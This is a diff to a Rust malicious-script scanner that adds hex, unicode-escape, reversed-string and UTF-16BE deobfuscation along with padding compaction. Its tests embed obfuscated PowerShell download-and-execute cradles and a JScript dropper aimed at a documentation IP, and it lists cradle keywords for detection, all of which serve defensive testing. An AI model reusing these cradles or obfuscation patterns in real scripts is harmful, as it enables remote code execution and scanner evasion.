@@ -90,14 +90,61 @@ pub fn analyze_file_spoofing(path: &Path, is_pe_magic: bool, out: &mut Vec<Findi
     }
 }
 
-/// Strips PowerShell backtick (`` ` ``) and cmd caret (`^`) escape obfuscation before rule matching.
-/// Only counts *non-standard* in-word escapes as obfuscation so normal PS escapes (`` `n ``, `` `r ``,
-/// `` `t ``, `` `" ``, `` `$ ``, line-continuations) and regex `^` anchors never false-positive.
-fn deobfuscate_script_text(text: &str) -> (String, usize, usize) {
+/// Unescapes `\xNN` and `\u00NN` printable-ASCII string escapes used to hide JS/VBS/HTA/PS payloads.
+/// Returns `(unescaped_text, escaped_alnum_count)`.
+fn unescape_hex_unicode_literals(text: &str) -> (String, usize) {
+    let bytes = text.as_bytes();
+    if !bytes.contains(&b'\\') {
+        return (text.to_string(), 0);
+    }
     let mut out = String::with_capacity(text.len());
+    let mut obf_alnum = 0usize;
+    let mut i = 0usize;
+    while i < bytes.len() {
+        if bytes[i] == b'\\' && i + 3 < bytes.len() && (bytes[i + 1] == b'x' || bytes[i + 1] == b'X')
+            && let (Some(hi), Some(lo)) = (hex_nibble(bytes[i + 2]), hex_nibble(bytes[i + 3]))
+        {
+            let v = (hi << 4) | lo;
+            if (0x20..=0x7E).contains(&v) {
+                if v.is_ascii_alphanumeric() {
+                    obf_alnum += 1;
+                }
+                out.push(v as char);
+                i += 4;
+                continue;
+            }
+        } else if bytes[i] == b'\\'
+            && i + 5 < bytes.len()
+            && (bytes[i + 1] == b'u' || bytes[i + 1] == b'U')
+            && bytes[i + 2] == b'0'
+            && bytes[i + 3] == b'0'
+            && let (Some(hi), Some(lo)) = (hex_nibble(bytes[i + 4]), hex_nibble(bytes[i + 5]))
+        {
+            let v = (hi << 4) | lo;
+            if (0x20..=0x7E).contains(&v) {
+                if v.is_ascii_alphanumeric() {
+                    obf_alnum += 1;
+                }
+                out.push(v as char);
+                i += 6;
+                continue;
+            }
+        }
+        let ch = text[i..].chars().next().unwrap_or('\0');
+        out.push(ch);
+        i += ch.len_utf8();
+    }
+    (out, obf_alnum)
+}
+
+/// Strips PowerShell backtick (`` ` ``), cmd caret (`^`), and `\xNN`/`\u00NN` escape obfuscation
+/// before rule matching. Returns `(deobfuscated, obf_backticks, obf_carets, obf_hex_escapes)`.
+fn deobfuscate_script_text(text: &str) -> (String, usize, usize, usize) {
+    let (unesc, obf_hex_escapes) = unescape_hex_unicode_literals(text);
+    let mut out = String::with_capacity(unesc.len());
     let mut obf_backticks = 0usize;
     let mut obf_carets = 0usize;
-    let mut chars = text.chars().peekable();
+    let mut chars = unesc.chars().peekable();
     let mut prev_alnum = false;
     while let Some(ch) = chars.next() {
         if ch == '`' {
@@ -126,7 +173,7 @@ fn deobfuscate_script_text(text: &str) -> (String, usize, usize) {
         prev_alnum = ch.is_ascii_alphanumeric();
         out.push(ch);
     }
-    (out, obf_backticks, obf_carets)
+    (out, obf_backticks, obf_carets, obf_hex_escapes)
 }
 
 fn has_ascii_word(haystack: &str, word: &str) -> bool {
@@ -189,19 +236,16 @@ pub fn analyze_script_content(path: &Path, data: &[u8], out: &mut Vec<Finding>) 
         return false;
     }
 
-    // Cap decoded text at 1 MiB for speed & memory safety; for >1 MiB scripts, inspect BOTH
-    // first 512 KiB and last 512 KiB (defeats multi-megabyte comment/junk-padding tail evasion).
+    // For scripts <= 1 MiB decode directly; for larger padded scripts (up to 32 MiB), run a
+    // padding-compacting pass across the ENTIRE file (strips comments, blank lines, and repeated
+    // junk lines so payloads hidden anywhere—head, middle, or tail—are always exposed).
     const MAX_SCRIPT_BYTES: usize = 1024 * 1024;
     let text: std::borrow::Cow<'_, str> = if data.len() > MAX_SCRIPT_BYTES {
-        const HALF: usize = MAX_SCRIPT_BYTES / 2;
-        let head = decode_script_bytes(&data[..HALF]);
-        let tail_start = (data.len() - HALF) & !1;
-        let tail = decode_script_bytes(&data[tail_start..]);
-        std::borrow::Cow::Owned(format!("{head}\n{tail}"))
+        std::borrow::Cow::Owned(compact_padded_script(data, MAX_SCRIPT_BYTES))
     } else {
         decode_script_bytes(data)
     };
-    let (deobf, raw_backticks, raw_carets) = deobfuscate_script_text(&text);
+    let (deobf, raw_backticks, raw_carets, raw_hex_esc) = deobfuscate_script_text(&text);
     let lower = deobf.to_ascii_lowercase();
 
     // If not a script extension, require at least one script-host token before running heuristics.
@@ -224,7 +268,7 @@ pub fn analyze_script_content(path: &Path, data: &[u8], out: &mut Vec<Finding>) 
         }
     }
 
-    score_script_text(&lower, "", raw_backticks, raw_carets, out);
+    score_script_text(&lower, "", raw_backticks, raw_carets, raw_hex_esc, out);
 
     // Stage-1 Pure-Rust LOLBin Autoencoder catches novel/unseen structural obfuscation.
     if let Some(ae_finding) = score_lolbin_anomaly(&text) {
@@ -234,10 +278,10 @@ pub fn analyze_script_content(path: &Path, data: &[u8], out: &mut Vec<Finding>) 
     // Extract & decode Base64 blobs (handles UTF-16LE `-enc`, UTF-8, and Gzip/Deflate-packed stagers).
     let allow_raw_deflate = lower.contains("deflatestream");
     for decoded in extract_decoded_base64_with_opts(&deobf, allow_raw_deflate) {
-        let (dec_deobf, db, dc) = deobfuscate_script_text(&decoded);
+        let (dec_deobf, db, dc, dh) = deobfuscate_script_text(&decoded);
         let dec_lower = dec_deobf.to_ascii_lowercase();
         let before = out.len();
-        score_script_text(&dec_lower, "[decoded-b64] ", db, dc, out);
+        score_script_text(&dec_lower, "[decoded-b64] ", db, dc, dh, out);
         if out.len() > before {
             out.push(Finding::new(
                 "SCRIPT.OBFUSCATED_BASE64_PAYLOAD",
@@ -251,10 +295,10 @@ pub fn analyze_script_content(path: &Path, data: &[u8], out: &mut Vec<Finding>) 
 
     // Decode Invoke-Obfuscation decimal `[int[]]/[byte[]]->[char]` array payloads and re-score.
     if let Some(char_decoded) = extract_char_array_payload(&deobf) {
-        let (c_deobf, cb, cc) = deobfuscate_script_text(&char_decoded);
+        let (c_deobf, cb, cc, ch) = deobfuscate_script_text(&char_decoded);
         let c_lower = c_deobf.to_ascii_lowercase();
         let before = out.len();
-        score_script_text(&c_lower, "[decoded-char] ", cb, cc, out);
+        score_script_text(&c_lower, "[decoded-char] ", cb, cc, ch, out);
         if out.len() > before
             || ["http://", "https://", "irm ", "iex", "powershell", "cmd.exe"]
                 .iter()
@@ -266,6 +310,48 @@ pub fn analyze_script_content(path: &Path, data: &[u8], out: &mut Vec<Finding>) 
                     Category::ScriptHeuristic,
                     35,
                     "Script reconstructs command/URL from numeric [char] array",
+                )
+                .with_mitre("T1027"),
+            );
+        }
+    }
+
+    // Decode hex-encoded script payloads (contiguous hex runs or 0xXX/\xXX byte sequences).
+    for hex_decoded in extract_decoded_hex_payloads(&deobf) {
+        let (h_deobf, hb, hc, hh) = deobfuscate_script_text(&hex_decoded);
+        let h_lower = h_deobf.to_ascii_lowercase();
+        let before = out.len();
+        score_script_text(&h_lower, "[decoded-hex] ", hb, hc, hh, out);
+        if out.len() > before {
+            out.push(
+                Finding::new(
+                    "SCRIPT.OBFUSCATED_HEX_PAYLOAD",
+                    Category::ScriptHeuristic,
+                    25,
+                    "Suspicious commands concealed inside hex-encoded payload",
+                )
+                .with_mitre("T1027"),
+            );
+            break;
+        }
+    }
+
+    // Recover reversed-string obfuscation across PowerShell, VBScript (`StrReverse`), and JS (`.reverse()`).
+    let has_reverse_idiom = lower.contains("[-1..-")
+        || lower.contains("::reverse(")
+        || lower.contains("strreverse(")
+        || lower.contains(".reverse()");
+    if has_reverse_idiom && lower.len() <= 64 * 1024 {
+        let reversed: String = lower.chars().rev().collect();
+        let before = out.len();
+        score_script_text(&reversed, "[reversed] ", 0, 0, 0, out);
+        if out.len() > before {
+            out.push(
+                Finding::new(
+                    "SCRIPT.REVERSED_PAYLOAD",
+                    Category::ScriptHeuristic,
+                    25,
+                    "Suspicious commands concealed via string reversal obfuscation",
                 )
                 .with_mitre("T1027"),
             );
@@ -284,11 +370,49 @@ pub fn analyze_script_content(path: &Path, data: &[u8], out: &mut Vec<Finding>) 
     true
 }
 
+/// Token-based PowerShell CLI flag counter handling ALL unambiguous PowerShell prefix flags
+/// (`-e`/`-ec`/`-en`/`-enc`, `-w 1`/`-w h`/`-win hid`, `-ep b`/`-ex u`, `-nop`/`-noni`, `/` prefix).
+pub(crate) fn count_ps_stealth_flags(lower: &str) -> (usize, bool) {
+    let toks: Vec<&str> = lower.split_whitespace().collect();
+    let (mut has_enc, mut has_win, mut has_ep, mut has_nop) = (false, false, false, false);
+    for i in 0..toks.len() {
+        let raw = toks[i].trim_matches(|c: char| matches!(c, '"' | '\'' | ';' | '(' | ')'));
+        let Some(flag) = raw.strip_prefix('-').or_else(|| raw.strip_prefix('/')) else { continue };
+        let next = toks
+            .get(i + 1)
+            .map(|t| t.trim_matches(|c: char| matches!(c, '"' | '\'' | ';' | '(' | ')')))
+            .unwrap_or("");
+        if flag == "e"
+            || flag == "ec"
+            || flag == "en"
+            || (flag.len() >= 3 && "encodedcommand".starts_with(flag))
+        {
+            has_enc = true;
+        } else if (flag == "w" || (flag.len() >= 2 && "windowstyle".starts_with(flag)))
+            && (next == "1" || (!next.is_empty() && "hidden".starts_with(next)))
+        {
+            has_win = true;
+        } else if (flag == "ep" || (flag.len() >= 2 && "executionpolicy".starts_with(flag)))
+            && !next.is_empty()
+            && ("bypass".starts_with(next) || "unrestricted".starts_with(next))
+        {
+            has_ep = true;
+        } else if (flag.len() >= 3 && "noprofile".starts_with(flag))
+            || (flag.len() >= 4 && "noninteractive".starts_with(flag))
+        {
+            has_nop = true;
+        }
+    }
+    let count = usize::from(has_enc) + usize::from(has_win) + usize::from(has_ep) + usize::from(has_nop);
+    (count, has_enc)
+}
+
 fn score_script_text(
     lower: &str,
     prefix: &str,
     backticks: usize,
     carets: usize,
+    hex_escapes: usize,
     out: &mut Vec<Finding>,
 ) {
     let mut push = |id: &str, score: u32, detail: &str, mitre: Option<&str>| {
@@ -310,10 +434,10 @@ fn score_script_text(
 
     // 2. Download-and-execute cradle (word-bounded + 400-char proximity window including actual
     // network/URL context so manifest files with `HelpInfoURI = 'https://...'` never false-positive).
-    const EXEC_TOKENS: &[&str] = &["iex", "invoke-expression", "start-process", "wscript.shell", "shellexecute"];
+    const EXEC_TOKENS: &[&str] = &["iex", "invoke-expression", "start-process", "saps", "wscript.shell", "shellexecute"];
     const DOWNLOAD_TOKENS: &[&str] = &[
         ".downloadstring(", ".downloadfile(", "net.webclient", "invoke-webrequest",
-        "invoke-restmethod", "irm", "bitsadmin", "certutil", "xmlhttp", "adodb.stream",
+        "invoke-restmethod", "irm", "iwr", "bitsadmin", "certutil", "xmlhttp", "adodb.stream",
     ];
     const NET_CONTEXT: &[&str] = &[
         "http://", "https://", "net.webclient", ".downloadstring(", ".downloadfile(", "urlcache",
@@ -383,14 +507,8 @@ fn score_script_text(
         push("SCRIPT.AV_TAMPER", 60, "Attempts to disable real-time AV protection, add exclusions, or patch AMSI", Some("T1562.001"));
     }
 
-    // 4. Hidden / bypassed PowerShell invocation flags stacked together (including `-e ` / `-ec `).
-    let ps_evasion_flags = [
-        "-enc", "-encodedcommand", " -ec ", " -en ", " -e ",
-        "-w hidden", "-windowstyle hidden", "-ep bypass", "-executionpolicy bypass", "-nop", "-noprofile",
-    ]
-    .iter()
-    .filter(|f| lower.contains(**f))
-    .count();
+    // 4. Hidden / bypassed PowerShell invocation flags stacked together (token prefix parser).
+    let (ps_evasion_flags, _) = count_ps_stealth_flags(lower);
     if ps_evasion_flags >= 2 {
         push(
             "SCRIPT.PS_EVASION_FLAGS",
@@ -408,30 +526,44 @@ fn score_script_text(
         push("SCRIPT.PERSISTENCE", 25, "Contains persistence setup (Run key, Scheduled Task, or WMI consumer)", None);
     }
 
-    // 6. Heavy non-standard backtick or in-word cmd caret obfuscation.
-    if backticks >= 5 || carets >= 6 {
+    // 6. Heavy non-standard backtick, in-word cmd caret, or hex/unicode escape obfuscation.
+    if backticks >= 5 || carets >= 6 || hex_escapes >= 10 {
         push(
             "SCRIPT.BACKTICK_OBFUSCATION",
             25,
-            &format!("Heavy shell escape obfuscation ({backticks} backticks, {carets} carets)"),
+            &format!("Heavy shell/string escape obfuscation ({backticks} backticks, {carets} carets, {hex_escapes} hex/unicode escapes)"),
             Some("T1027.010"),
         );
     }
 }
 
-fn looks_like_utf16le_no_bom(slice: &[u8]) -> bool {
+/// Detects BOM-less UTF-16LE (`Some(true)`) or UTF-16BE (`Some(false)`) ASCII-heavy scripts.
+fn detect_utf16_no_bom(slice: &[u8]) -> Option<bool> {
     let sample = &slice[..slice.len().min(512)];
     if sample.len() < 16 || sample.len() % 2 != 0 {
-        return false;
+        return None;
     }
     let pairs = sample.len() / 2;
-    let ascii_le = sample
+    let is_text_byte = |b: u8| b == b'\t' || b == b'\n' || b == b'\r' || (0x20..=0x7E).contains(&b);
+    let le = sample
         .as_chunks::<2>()
         .0
         .iter()
-        .filter(|&&[lo, hi]| hi == 0 && (lo == b'\t' || lo == b'\n' || lo == b'\r' || (0x20..=0x7E).contains(&lo)))
+        .filter(|&&[lo, hi]| hi == 0 && is_text_byte(lo))
         .count();
-    ascii_le * 10 >= pairs * 8
+    if le * 10 >= pairs * 8 {
+        return Some(true);
+    }
+    let be = sample
+        .as_chunks::<2>()
+        .0
+        .iter()
+        .filter(|&&[hi, lo]| hi == 0 && is_text_byte(lo))
+        .count();
+    if be * 10 >= pairs * 8 {
+        return Some(false);
+    }
+    None
 }
 
 fn decode_script_bytes(slice: &[u8]) -> std::borrow::Cow<'_, str> {
@@ -445,21 +577,64 @@ fn decode_script_bytes(slice: &[u8]) -> std::borrow::Cow<'_, str> {
             .collect();
         return std::borrow::Cow::Owned(String::from_utf16_lossy(&units));
     }
-    if looks_like_utf16le_no_bom(slice) {
+    if let Some(is_le) = detect_utf16_no_bom(slice) {
         let units: Vec<u16> = slice
             .as_chunks::<2>()
             .0
             .iter()
-            .map(|&c| u16::from_le_bytes(c))
+            .map(|&c| if is_le { u16::from_le_bytes(c) } else { u16::from_be_bytes(c) })
             .collect();
         return std::borrow::Cow::Owned(String::from_utf16_lossy(&units));
     }
     String::from_utf8_lossy(slice)
 }
 
+/// Compacts >1 MiB scripts across the full file by stripping blank lines, pure comment lines,
+/// and excessive repeated junk lines so payloads hidden at any offset are retained.
+fn compact_padded_script(data: &[u8], max_out: usize) -> String {
+    use std::collections::HashMap;
+    let decoded = decode_script_bytes(data);
+    let mut out = String::with_capacity(max_out.min(256 * 1024));
+    let mut seen: HashMap<&str, u8> = HashMap::new();
+    for line in decoded.lines() {
+        let t = line.trim();
+        if t.is_empty()
+            || t.starts_with('#')
+            || t.starts_with("//")
+            || t.starts_with("::")
+            || t.starts_with('\'')
+            || t.len() >= 4 && t[..4].eq_ignore_ascii_case("rem ")
+        {
+            continue;
+        }
+        if seen.len() < 4096 {
+            let cnt = seen.entry(t).or_insert(0);
+            if *cnt >= 2 {
+                continue;
+            }
+            *cnt += 1;
+        }
+        if out.len() + t.len() + 1 > max_out {
+            break;
+        }
+        out.push_str(t);
+        out.push('\n');
+    }
+    if out.is_empty() {
+        // Fallback if file had only comment/blank lines or no newlines: keep head + tail.
+        let half = max_out / 2;
+        let head: String = decoded.chars().take(half).collect();
+        let tail_chars = decoded.len().saturating_sub(half);
+        let tail = decoded.get(tail_chars..).unwrap_or("");
+        format!("{head}\n{tail}")
+    } else {
+        out
+    }
+}
+
 fn looks_like_text(data: &[u8]) -> bool {
     if (data.len() >= 4 && (data[0..2] == [0xFF, 0xFE] || data[0..2] == [0xFE, 0xFF]))
-        || looks_like_utf16le_no_bom(data)
+        || detect_utf16_no_bom(data).is_some()
     {
         return true;
     }
@@ -580,6 +755,48 @@ fn extract_char_array_payload(text: &str) -> Option<String> {
         }
     }
     (!best.is_empty()).then_some(best)
+}
+
+/// Finds contiguous even-length hex strings (>= 32 hex chars) and decodes any that yield readable script text.
+fn extract_decoded_hex_payloads(text: &str) -> Vec<String> {
+    let mut results = Vec::new();
+    let bytes = text.as_bytes();
+    let mut i = 0;
+    while i < bytes.len() && results.len() < 4 {
+        if bytes[i].is_ascii_hexdigit() {
+            let start = i;
+            while i < bytes.len() && bytes[i].is_ascii_hexdigit() {
+                i += 1;
+            }
+            let len = i - start;
+            if (32..=16384).contains(&len) && len % 2 == 0 {
+                let mut raw = Vec::with_capacity(len / 2);
+                let mut ok = true;
+                for pair in bytes[start..i].as_chunks::<2>().0 {
+                    let (Some(hi), Some(lo)) = (hex_nibble(pair[0]), hex_nibble(pair[1])) else {
+                        ok = false;
+                        break;
+                    };
+                    raw.push((hi << 4) | lo);
+                }
+                if ok && let Some(s) = bytes_to_readable_script(&raw) {
+                    results.push(s);
+                }
+            }
+        } else {
+            i += 1;
+        }
+    }
+    results
+}
+
+fn hex_nibble(b: u8) -> Option<u8> {
+    match b {
+        b'0'..=b'9' => Some(b - b'0'),
+        b'a'..=b'f' => Some(b - b'a' + 10),
+        b'A'..=b'F' => Some(b - b'A' + 10),
+        _ => None,
+    }
 }
 
 fn is_b64_char(b: u8) -> bool {
@@ -706,11 +923,40 @@ mod utf16_tests {
         assert!(analyze_script_content(Path::new("cs.ps1"), ps_cs, &mut f3));
         assert!(score_findings(&f3) >= 70, "ComSpec char-array PS must be MALICIOUS: {f3:?}");
 
-        // 4. 2.2 MiB comment-padded script with cradle at tail
-        let mut big = vec![b'#'; 2_200_000];
-        big.extend_from_slice(b"\npowershell -nop -w hidden -ep bypass -c \"IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.9/t')\"");
+        // 4. 2.2 MiB comment-padded script with cradle at tail AND middle
+        let mut big = vec![b'#'; 1_200_000];
+        big.push(b'\n');
+        big.extend_from_slice(b"powershell -nop -w hidden -ep bypass -c \"IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.9/m')\"\n");
+        big.extend_from_slice(&vec![b'#'; 1_200_000]);
         let mut f4 = Vec::new();
         assert!(analyze_script_content(Path::new("big.ps1"), &big, &mut f4));
-        assert!(score_findings(&f4) >= 70, "Padded 2.2 MiB PS tail must be MALICIOUS: {f4:?}");
+        assert!(score_findings(&f4) >= 70, "Middle-padded 2.4 MiB PS must be MALICIOUS: {f4:?}");
+
+        // 5. Hex-encoded PowerShell cradle + BOM-less UTF-16BE
+        let hex_src = b"IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.9/h')";
+        let hex_s: String = hex_src.iter().map(|b| format!("{b:02x}")).collect();
+        let ps_hex = format!("$h='{hex_s}'; IEX $h");
+        let mut f5 = Vec::new();
+        assert!(analyze_script_content(Path::new("hex.ps1"), ps_hex.as_bytes(), &mut f5));
+        assert!(score_findings(&f5) >= 70, "Hex-encoded PS must be MALICIOUS: {f5:?}");
+
+        let be_bytes: Vec<u8> = "powershell -nop -w 1 -ep unrestricted -c \"iwr http://198.51.100.9/be | iex\""
+            .encode_utf16()
+            .flat_map(u16::to_be_bytes)
+            .collect();
+        let mut f6 = Vec::new();
+        assert!(analyze_script_content(Path::new("be.ps1"), &be_bytes, &mut f6));
+        assert!(score_findings(&f6) >= 70, "BOM-less UTF-16BE + -w 1 + iwr must be MALICIOUS: {f6:?}");
+
+        // 6. JS \xNN/\u00NN escapes + PowerShell reversed string
+        let js_esc = br#"var x=new ActiveXObject("\x4d\x53\x58\x4d\x4c\x32\x2e\x58\x4d\x4c\x48\x54\x54\x50");x.open("GET","\x68\x74\x74\x70://198.51.100.9/e.exe",false);var s=new ActiveXObject("\u0041\u0044\u004f\u0044\u0042.Stream");s.SaveToFile("a.exe",2);new ActiveXObject("\x57\x53\x63\x72\x69\x70\x74\x2e\x53\x68\x65\x6c\x6c").Run("a.exe",0);"#;
+        let mut f7 = Vec::new();
+        assert!(analyze_script_content(Path::new("esc.js"), js_esc, &mut f7));
+        assert!(score_findings(&f7) >= 70, "JS \\xNN/\\u00NN escapes must be MALICIOUS: {f7:?}");
+
+        let rev_ps = b"$s=\")'r/9.001.15.891//:ptth'(gnirtSdaolnwoD.)tneilCbeW.teN tcejbO-weN( XEI\";$c=-join $s[-1..-($s.Length)];IEX $c";
+        let mut f8 = Vec::new();
+        assert!(analyze_script_content(Path::new("rev.ps1"), rev_ps, &mut f8));
+        assert!(score_findings(&f8) >= 70, "Reversed PS cradle must be MALICIOUS: {f8:?}");
     }
 }
